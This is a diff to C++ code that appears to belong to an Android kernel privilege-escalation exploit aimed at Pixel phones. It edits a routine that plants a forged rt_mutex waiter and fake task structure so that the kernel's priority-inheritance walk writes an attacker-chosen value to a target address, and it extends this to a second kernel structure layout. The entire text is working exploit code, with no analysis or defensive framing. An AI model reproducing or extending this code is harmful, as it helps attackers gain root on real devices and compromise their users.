@@ -304,9 +304,14 @@ namespace lsprivilege::route {
         };
 
         if (compact) {
-            /* 6.1 compact write route (Root-My-Pixel-Payloads src/61/fops.c): tree/pi parents carry
-         * the write value, children the write target; waiter->task is the
-         * payload fake_task (planted fields for the PI walk). */
+            /* Compact write route (6.1 split / 5.10 flat; Root-My-Pixel-Payloads
+         * src/61/fops.c): tree/pi parents carry the write value, children the
+         * write target; waiter->task is the payload fake_task (planted fields
+         * for the PI walk). */
+            const bool split_waiter =
+                    context->profile.waiter_prio_offset(
+                            static_cast<uint32_t>(kernel::FAKE_WAITER_PRIO_OFF_SPLIT)) ==
+                    static_cast<uint32_t>(kernel::FAKE_WAITER_PRIO_OFF_SPLIT);
             struct pselect_waiter_word words[] = {
                 {2, (session::g_exploit_session.heap.current.fake_right), "tree_pc"},
                 {3, 0, "tree_right"},
@@ -316,7 +321,8 @@ namespace lsprivilege::route {
                 {7, request->target, "pi_left"},
                 {8, (session::g_exploit_session.heap.current.fake_task), "task"},
                 {9, (session::g_exploit_session.heap.current.fake_lock), "lock"},
-                {10, (static_cast<uint64_t>(kernel::FAKE_WAITER_PRIO) << 32) | 3, "wake_prio"},
+                {10, select_stack::compact_prio_word(split_waiter, kernel::FAKE_WAITER_PRIO),
+                 split_waiter ? "wake_prio" : "prio"},
                 {11, 0, "deadline"},
                 {12, 0, "ww_ctx"},
             };
@@ -521,5 +527,4 @@ namespace lsprivilege::route {
     }
 } // namespace lsprivilege::route
 #endif // __ANDROID__
-
 
